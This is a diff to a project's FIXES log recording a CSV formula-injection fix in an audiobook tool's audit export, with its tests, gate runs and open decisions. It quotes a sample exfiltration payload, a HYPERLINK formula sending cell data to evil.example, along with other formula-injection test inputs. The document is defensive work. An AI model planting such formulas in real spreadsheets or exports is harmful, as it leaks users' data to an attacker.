@@ -1,4 +1,94 @@
-# FIXES — pass/wq-2026-12-24-support-10
+# FIXES — pass/wq-2026-12-24-support-11
+
+## 2026-12-24-support-11 — MED SECURITY — Audit CSV exports untrusted spreadsheet formulas
+
+Target `pass/wq-2026-12-24-support-11` in `/opt/data/wt-wq-2026-12-24-support-11`, base `06928d1`,
+fix commit `ad4889e`. Source `review-2026-12-24-support-08b374b.md`.
+
+### The problem, at base
+
+`cli.cmd_audit` built each row from `unit.rel_path`, the path guesses and catalogue text (title, authors,
+narrators, notes), then called `writer.writerows(rows)` unchanged. A folder named
+`=HYPERLINK("http://evil.example/?"&A1,"click")` went into `/config/audit.csv` as written. CSV quoting
+keeps the cell boundary but does not stop a spreadsheet from evaluating the formula when the operator
+opens the report.
+
+### What changed
+
+- `audiobind/cli.py`: new `_spreadsheet_safe(value)`, applied to every cell at the `writerows` call
+  (the export boundary). The row dicts are not changed, so the confidence summary printed after the
+  export is unaffected. A **text** cell gets a leading `'` when it starts with `=`, `+`, `-`, `@`, tab,
+  CR or LF (the OWASP CSV-injection set), or when one of those characters comes right after leading
+  spaces (an import with "trim spaces" would otherwise expose it). Numbers (`score`, `margin`, `hours`,
+  `parts`, `files`, `match_hours`) are not strings and are written unchanged, so a negative `margin`
+  stays `-0.05` and not `'-0.05`.
+- `docs/using.md` CLI section: one paragraph on the escaping.
+- `audit.csv` is the only CSV writer in `audiobind/` (checked with `grep csv.writer|DictWriter`).
+
+Tests: new `tests/test_audit_csv_formula.py`, 2 tests. Both run `cli.cmd_audit` end to end with
+`discover_units` and `audit_unit` stubbed, then read the real `audit.csv` back with `csv.DictReader`.
+- `test_formula_leading_text_is_neutralised`: an `=HYPERLINK` rel_path, a `+cmd|…` author guess, an
+  `  =1+1` title guess, `@SUM` match title, `-2+3` author and a `\t=1+1` note all come back prefixed.
+  No text column opens with a formula character.
+- `test_plain_text_and_numbers_unchanged`: plain text is not touched, and `margin -0.05`, `score 0.42`
+  and `hours 10.25` stay numbers.
+
+**Fail before, pass after.** With the fix commit's `audiobind/cli.py` set aside (temporary tagged stash
+of only that file, applied back and dropped afterwards), the new file fails:
+
+```
+FAIL: test_formula_leading_text_is_neutralised (tests.test_audit_csv_formula.TestAuditCsvFormula.test_formula_leading_text_is_neutralised)
+AssertionError: '=HYPERLINK("http://evil.example/?"&A1,"click")' != '\'=HYPERLINK("http://evil.example/?"&A1,"click")'
+Ran 2 tests in 0.005s
+FAILED (failures=1)
+```
+
+With the fix: `Ran 2 tests in 0.004s` / `OK`. The second test is a control and passes both ways.
+
+### Gate (at `ad4889e`)
+
+**Run 1** (`/tmp/wq-2026-12-24-support-11-gate.py`, the brief's three commands in order):
+
+```
+===== unittest exit=-11 elapsed=144s          <- SIGSEGV, no "Ran" line
+FAILURES: none
+===== verify-page exit=0 elapsed=2s            (VERIFY_PORT=18099)
+All checks passed!
+===== ruff exit=0 elapsed=0s                   (ruff 0.17.4, --select E9,F63,F7,F82)
+GATE-DONE rc=[-11, 0, 0]
+```
+
+The unittest step segfaulted. Its log ended with `test_audit_p6_apikeys` credential-refusal lines. That
+is the same place the known intermittent SIGSEGV hit on 2026-12-20 (ux-1) and 2026-12-21 (core-2), at
+the threaded `test_audit_p7_discover` worker tests that run next. This change touches only
+`cmd_audit` and a new test module, and neither starts a thread. That made it a reconciled diagnostic
+rerun with faulthandler, not a blind retry.
+
+**Run 2**: `python3 -X faulthandler -m unittest discover -s tests -v` on the same commit:
+
+```
+HEAD ad4889e
+exit 0; 5759 lines
+Ran 4890 tests in 1103.188s
+OK
+```
+
+Both new tests are in that run (`test_formula_leading_text_is_neutralised ... ok`,
+`test_plain_text_and_numbers_unchanged ... ok`). The verify-page and ruff results above are from the
+same commit.
+
+Full lint compared with the base (`briefs/tools/ruff_stats_s5.py --base=HEAD`, before the commit): the
+same counts on every rule. After wrapping one long test line, E501 is 1046 on both.
+
+### Needs decision
+
+- **Intermittent suite SIGSEGV (third occurrence).** It recurred on a third branch, in the same place,
+  and the faulthandler rerun passed again, so there is still no traceback. It is not caused by this
+  finding, but it is not fixed either. Owner: decide whether to make `-X faulthandler` the default in
+  the gate so the next crash leaves a traceback.
+- **Escaping choice.** Cells get a `'` prefix and are not dropped or rejected, so a folder genuinely
+  named `-ism` shows as `'-ism` in `audit.csv`. Nothing in the repo reads `audit.csv` back. If some
+  downstream tool parses it, it now sees the `'` prefix.
 
 ## 2026-12-24-support-10 — MED BUG — An unreadable library root looks like a successful empty scan
 
